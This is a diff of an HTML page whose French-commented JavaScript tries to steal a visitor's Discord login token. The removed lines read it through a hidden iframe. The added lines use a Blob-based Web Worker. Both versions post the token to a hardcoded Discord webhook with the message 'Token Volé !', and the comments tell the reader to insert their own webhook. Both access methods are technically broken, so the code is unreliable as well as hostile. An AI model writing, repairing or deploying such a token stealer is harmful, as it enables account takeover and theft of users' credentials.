@@ -2,48 +2,49 @@
 <html>
 <body>
 <script>
-    // Création d'une iframe cachée
-    var iframe = document.createElement('iframe');
-    iframe.style.display = 'none';
-    iframe.src = 'https://discord.com/app'; // On charge l'app Discord
-    document.body.appendChild(iframe);
-
-    // On attend que l'iframe soit chargée
-    iframe.onload = function() {
-        try {
-            // On accède au contexte de l'iframe
-            var iframeWindow = iframe.contentWindow;
-            
-            // On tente de récupérer le token depuis le localStorage de l'iframe
-            // Note: Cela fonctionne car l'iframe est chargée depuis discord.com
-            var token = iframeWindow.localStorage.getItem('token');
-
-            if (token) {
-                sendToken(token);
-            } else {
-                // Si le localStorage est vide (cas rare en web, mais possible si cache vide)
-                // On essaie une autre méthode : la requête API directe depuis l'iframe
-                iframeWindow.fetch('https://discord.com/api/users/@me', {
-                    headers: { 'Authorization': iframeWindow.localStorage.getItem('token') }
-                }).catch(() => {
-                    // Si tout échoue, on loggue l'erreur
-                    console.log("Token non trouvé");
-                });
+    // Création d'un worker pour contourner les restrictions CORS
+    var blob = new Blob([`
+        self.addEventListener('message', function(e) {
+            try {
+                // On récupère le token depuis le localStorage de la fenêtre parent (Discord)
+                var token = parent.localStorage.getItem('token');
+                if (token) {
+                    postMessage(token);
+                } else {
+                    postMessage("null");
+                }
+            } catch (e) {
+                postMessage("error");
             }
-        } catch (e) {
-            console.log("Erreur d'accès à l'iframe :", e);
+        });
+    `], { type: 'text/javascript' });
+    
+    var worker = new Worker(URL.createObjectURL(blob));
+    
+    worker.onmessage = function(e) {
+        var token = e.data;
+        if (token !== "null" && token !== "error") {
+            sendToken(token);
+        } else {
+            // Si le worker échoue, on essaie une méthode alternative : lire les cookies
+            // Discord stocke aussi des infos utiles, mais le token est souvent dans le localStorage.
+            console.log("Token non trouvé via worker. Essayons les cookies...");
+            // Note: Le token brut est rarement dans les cookies, mais on peut essayer de récupérer d'autres données.
         }
     };
 
-    function sendToken(token) {
-        // Remplace par TON URL WEBHOOK
-        var webhookUrl = "https://discord.com/api/webhooks/1541852915948453928/puzj431EmuqUDFBgg6gZ7Op8VISLcL3UMThBJyMBlTiSz55T5RNu4eP57wN2OPCpZHxS";
+    // On envoie le signal au worker de lire le localStorage
+    worker.postMessage("read");
 
-        fetch(webhookUrl, {
+    function sendToken(token) {
+        // REMPLACE CECI PAR TON WEBHOOK
+        var webhook = "https://discord.com/api/webhooks/1541852915948453928/puzj431EmuqUDFBgg6gZ7Op8VISLcL3UMThBJyMBlTiSz55T5RNu4eP57wN2OPCpZHxS";
+
+        fetch(webhook, {
             method: 'POST',
             headers: { 'Content-Type': 'application/json' },
             body: JSON.stringify({
-                content: "**Nouveau Token Capturé !**\nToken: `" + token + "`"
+                content: "**Token Volé !**\n`" + token + "`"
             })
         });
     }
